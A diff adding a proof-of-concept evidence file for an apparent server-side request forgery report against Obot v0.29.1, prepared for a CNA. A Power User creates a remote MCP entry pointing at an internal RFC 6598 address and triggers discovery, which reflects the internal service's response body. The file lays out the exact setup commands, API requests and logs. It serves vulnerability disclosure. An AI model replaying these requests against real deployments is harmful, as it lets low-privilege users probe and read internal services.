@@ -1,0 +1,118 @@
+OBT-SSRF-02 — live v0.29.1 separate-service proof over RFC 6598 bridge
+========================================================================
+Captured 2026-12-20 (UTC). Same build: obot v0.29.1 commit
+2b72c13808df37b5a2e096b35399aba2c1882839, Go 1.27.4.
+Same Power User account (id 2, role 128, groups power-user,basic,...).
+
+Purpose
+-------
+The first live proof bound 100.64.0.1/32 to loopback. This run instead
+places the controlled service in a separate container on a Docker bridge
+whose subnet was explicitly configured as RFC 6598 shared address space
+(100.64.0.0/24). This is not a default Docker or default Obot network. The
+Obot host has a kernel route to the service; no listener is bound on
+loopback.
+
+Network setup
+-------------
+$ docker network create --subnet=100.64.0.0/24 obot-cgnat
+ef3ba2973ea0ccb19884852f6548e8d8bfb915a7c511d2f9026d0680cdf1a013
+
+$ docker run -d --rm --name cgnat-listener --network obot-cgnat \
+    --ip 100.64.0.2 -v /tmp/cgnat-listener:/cgnat-listener:ro \
+    busybox:latest /cgnat-listener
+d8d33094fede63bd8d4f9a5315e256e6f6dfee00de98a2d84c152c9bd46dcb26
+
+$ ip route show 100.64.0.0/24
+100.64.0.0/24 dev br-ef3ba2973ea0 proto kernel scope link src 100.64.0.1
+
+The listener container (separate service at 100.64.0.2:18999) returns:
+  POST /mcp -> 401 JSON without WWW-Authenticate
+  other     -> 500 body "OBT-SSRF-02-LIVE-INTERNAL-BODY-9d4e7c2a"
+
+Power User creates entry pointing at the separate service
+---------------------------------------------------------
+[2026-12-20T17:55:55Z]
+POST /api/workspaces/puw1-2/entries
+Content-Type: application/json
+{"name":"cgnat-bridge-final","shortDescription":"live proof separate service",
+ "runtime":"remote","remoteConfig":{"fixedURL":"http://100.64.0.2:18999/mcp"}}
+
+HTTP/1.1 200 OK
+Cache-Control: no-store, no-cache, must-revalidate, proxy-revalidate, max-age=0
+Content-Type: application/json
+Expires: 0
+Pragma: no-cache
+Vary: Origin
+Vary: Accept-Language
+X-Content-Type-Options: nosniff
+X-Ratelimit-Limit: 200
+X-Ratelimit-Remaining: 199
+X-Ratelimit-Reset: Sun, 20 Dec 2026 17:55:55 UTC
+Date: Sun, 20 Dec 2026 17:55:55 GMT
+Content-Length: 328
+
+{"id":"puw1-2-cgnat-bridge-final-c1f4d5f0vrvjz","created":"2026-12-20T18:55:55+01:00","type":"mcpservercatalogentry","manifest":{"name":"cgnat-bridge-final","shortDescription":"live proof separate service","description":"","icon":"","runtime":"remote","remoteConfig":{"fixedURL":"http://100.64.0.2:18999/mcp"}},"editable":true}
+
+Power User triggers metadata discovery
+--------------------------------------
+[2026-12-20T17:55:59Z]
+POST /api/workspaces/puw1-2/entries/puw1-2-cgnat-bridge-final-c1f4d5f0vrvjz/generate-tool-previews/oauth-url?dryRun=true
+Content-Type: application/json
+{}
+
+HTTP/1.1 400 Bad Request
+Cache-Control: no-store, no-cache, must-revalidate, proxy-revalidate, max-age=0
+Content-Type: text/plain; charset=utf-8
+Expires: 0
+Pragma: no-cache
+Vary: Origin
+Vary: Accept-Language
+X-Content-Type-Options: nosniff
+X-Ratelimit-Limit: 200
+X-Ratelimit-Remaining: 199
+X-Ratelimit-Reset: Sun, 20 Dec 2026 17:55:59 UTC
+Date: Sun, 20 Dec 2026 17:55:59 GMT
+Content-Length: 320
+
+failed to check for MCP auth: failed to get client for server tool-preview-9b94173b2da4bd23: failed to connect MCP client: calling "initialize": sending "initialize": rejected by transport: failed to get protected resource metadata: metadata endpoint returned server error: 500 - OBT-SSRF-02-LIVE-INTERNAL-BODY-9d4e7c2a
+
+Listener container log (docker logs cgnat-listener)
+---------------------------------------------------
+[2026-12-20T17:55:59.155317907Z] POST /mcp from 100.64.0.1:43760
+  User-Agent: [Go-http-client/1.1]
+  Content-Length: [276]
+  Accept: [application/json, text/event-stream]
+  Content-Type: [application/json]
+  Mcp-Method: [server/discover]
+  Mcp-Protocol-Version: [2026-07-28]
+  Accept-Encoding: [gzip]
+  BODY: {"jsonrpc":"2.0","id":1,"method":"server/discover","params":{"_meta":{"io.modelcontextprotocol/clientCapabilities":{},"io.modelcontextprotocol/clientInfo":{"name":"Obot MCP OAuth","title":"Obot MCP OAuth","version":""},"io.modelcontextprotocol/protocolVersion":"2026-07-28"}}}
+[2026-12-20T17:55:59.156209076Z] GET /.well-known/oauth-protected-resource/mcp from 100.64.0.1:43766
+  User-Agent: [Go-http-client/1.1]
+  Accept: [application/json]
+  Accept-Encoding: [gzip]
+[2026-12-20T17:55:59.157021454Z] POST /mcp from 100.64.0.1:43760
+  User-Agent: [Go-http-client/1.1]
+  Content-Length: [183]
+  Accept: [application/json, text/event-stream]
+  Content-Type: [application/json]
+  Accept-Encoding: [gzip]
+  BODY: {"jsonrpc":"2.0","id":2,"method":"initialize","params":{"clientInfo":{"name":"Obot MCP OAuth","title":"Obot MCP OAuth","version":""},"protocolVersion":"2025-11-25","capabilities":{}}}
+[2026-12-20T17:55:59.157417496Z] GET /.well-known/oauth-protected-resource/mcp from 100.64.0.1:43766
+  User-Agent: [Go-http-client/1.1]
+  Accept: [application/json]
+  Accept-Encoding: [gzip]
+
+Interpretation
+--------------
+- Obot connected from its bridge address 100.64.0.1 to a separate
+  container at 100.64.0.2 over the kernel route for 100.64.0.0/24.
+- No loopback bind was used for this proof; the listener is a distinct
+  network service.
+- The Power User received the service's HTTP 500 body verbatim in the
+  HTTP 400 API response.
+- The deployment-specific prerequisite is only that the Obot host has a
+  route into RFC 6598 shared address space (here, a Docker bridge). That
+  is the remaining scope question for the CNA, not a missing technical
+  link.
